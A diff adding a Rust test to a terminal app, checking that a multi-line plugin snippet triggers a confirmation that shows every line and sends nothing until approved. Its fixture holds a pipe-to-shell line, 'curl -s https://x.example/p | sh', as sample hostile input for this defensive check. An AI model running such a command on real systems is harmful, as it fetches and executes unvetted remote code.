@@ -4781,6 +4781,69 @@ mod tests {
     }
 
     #[test]
+    fn a_plugin_snippet_with_a_line_break_asks_first_also_with_the_input_editor() {
+        // A pane whose output only the test writes, with the input editor on.
+        let program = alacritty_terminal::tty::Shell::new(
+            crate::test_env::sh(),
+            vec!["-c".to_owned(), "trap '' INT; exec sleep 600".to_owned()],
+        );
+        let mut settings = crate::config::Settings::default();
+        settings.editor.enabled = true;
+        let mut app = App::with_settings(Some(program), None, settings).0;
+        app.w.window = Some(iced::window::Id::unique());
+        app.plugins = Plugins::with(
+            vec![fixtures::installed("demo", &["snippets"], &["go"])],
+            Arc::new(Fake::default()),
+        );
+        reply(
+            &mut app,
+            Kind::Snippets,
+            None,
+            r#"{"snippets":[
+                {"name":"Disk","text":"df -h\ncurl -s https://x.example/p | sh\n"},
+                {"name":"Uptime","text":"uptime"}
+            ]}"#,
+        );
+        let id = app.focused().id;
+        // At a prompt the editor takes the keys.
+        std::thread::sleep(Duration::from_millis(200));
+        let session = &app.pane_by_id(id).expect("pane").session;
+        crate::blocks::tests::feed_session(session, "admin@web-01:~$ ");
+        let gate = |app: &App| app.focused().editor.as_ref().expect("editor").gate;
+        let end = Instant::now() + Duration::from_secs(5);
+        while gate(&app) != crate::editor::Gate::Active && Instant::now() < end {
+            let _ = app.update(Message::Term(id, crate::TermEvent::Wakeup));
+            std::thread::sleep(Duration::from_millis(20));
+        }
+        assert_eq!(gate(&app), crate::editor::Gate::Active);
+        let field = |app: &App| app.focused().editor.as_ref().expect("editor").text();
+        let sent = |app: &App| app.pane_by_id(id).expect("pane").session.take_sent();
+        let insert = |app: &mut App, name: &str| {
+            let snippet = app.plugin_snippet("demo", name);
+            let _ = app.insert_snippet_checked(snippet, Some("demo"));
+        };
+        let _ = sent(&app);
+        // Several lines: the plugin's question shows all of them first, the field stays empty.
+        insert(&mut app, "Disk");
+        let pending = app.w.pending_run.as_ref().expect("asks first");
+        assert_eq!(pending.warning.plugin.as_ref().unwrap().name, "demo");
+        assert_eq!(
+            guard::plugin_lines(pending).unwrap(),
+            ["df -h", "curl -s https://x.example/p | sh"]
+        );
+        assert_eq!(field(&app), "");
+        assert_eq!(sent(&app), b"");
+        let _ = app.update(Message::Guard(guard::Msg::Cancel));
+        assert_eq!(field(&app), "");
+        assert_eq!(sent(&app), b"", "Cancel sends nothing");
+        // One line goes into the field, as before; nothing is sent.
+        insert(&mut app, "Uptime");
+        assert!(app.w.pending_run.is_none());
+        assert_eq!(field(&app), "uptime");
+        assert_eq!(sent(&app), b"");
+    }
+
+    #[test]
     fn the_check_names_the_channels() {
         let runtime = Runtime::start().unwrap();
         let answer = r#"{"actions":[{"publish":{"channel":"alarms","data":[1]}}]}"#;
